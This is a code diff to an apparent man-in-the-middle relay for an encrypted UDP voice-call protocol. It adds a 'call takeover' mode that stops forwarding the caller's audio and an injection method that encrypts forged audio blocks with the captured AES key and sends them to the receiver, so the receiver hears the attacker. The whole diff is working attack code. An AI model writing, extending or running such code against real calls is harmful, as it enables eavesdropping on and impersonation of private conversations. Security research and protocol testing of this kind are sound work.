@@ -89,6 +89,8 @@ class InspectionRelay:
         self._udp_started = {}
         self._crack_kicked = False
         self.call_active = False
+        self._call_takeover = False
+        self._talk_seq = 10_000_000
         self._forge_dst = None
         self._forge_dir_byte = P.DIR_INITIATOR
         self._last_frame_time = {}
@@ -381,11 +383,35 @@ class InspectionRelay:
                 self._udp_decrypt(data, P.UDP_DIR_RESPONDER, "B->A")
             else:
                 self._src_udp_addr = addr
-                try:
-                    u.sendto(data, dst)
-                except OSError:
-                    pass
                 self._udp_decrypt(data, P.UDP_DIR_INITIATOR, "A->B")
+                if not (self.mode == "forge" and self._call_takeover):
+                    try:
+                        u.sendto(data, dst)
+                    except OSError:
+                        pass
+
+    def inject_call_block(self, block: bytes) -> bool:
+        if not self.call_active or self._udp is None:
+            return False
+        key = self.aes_key
+        if key is None:
+            return False
+        seq = self._talk_seq
+        self._talk_seq += 1
+        from .crypto_layers import AESLayer
+        try:
+            ct = AESLayer(key).encrypt(block, P.udp_nonce(P.UDP_DIR_INITIATOR, seq),
+                                       P.udp_aad(P.UDP_DIR_INITIATOR, seq))
+            self._udp.sendto(seq.to_bytes(8, "big") + ct, self.dest)
+        except OSError:
+            return False
+        return True
+
+    def set_call_takeover(self, on: bool) -> None:
+        self._call_takeover = on
+        if on:
+            self.on_log("[relay] *** CALL TAKEOVER - dropping the sender's voice; the receiver now "
+                        "hears the man in the middle ***")
 
     def _udp_decrypt(self, data: bytes, direction: int, label: str) -> None:
         if self.mode not in ("crack", "forge") or len(data) < 8:
